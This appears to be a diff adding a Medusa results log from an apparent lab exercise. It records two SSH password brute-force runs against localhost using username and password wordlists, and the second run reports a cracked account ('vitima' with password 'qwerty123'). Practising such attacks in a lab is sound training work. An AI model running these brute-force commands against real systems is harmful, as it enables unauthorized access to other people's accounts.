@@ -1,0 +1,7 @@
+# Medusa v.2.3 (2026-12-19 18:01:16)
+# medusa -h 127.0.0.1 -U usuarios.txt -P senhas.txt -M ssh -t 4 -O resultado.txt 
+# Medusa has finished (2026-12-19 18:01:46).
+# Medusa v.2.3 (2026-12-19 18:03:03)
+# medusa -h 127.0.0.1 -U usuarios.txt -P senhas.txt -M ssh -t 1 -O resultado.txt 
+2026-12-19 18:04:13 ACCOUNT FOUND: [ssh] Host: 127.0.0.1 User: vitima Password: qwerty123 [SUCCESS]
+# Medusa has finished (2026-12-19 18:04:32).
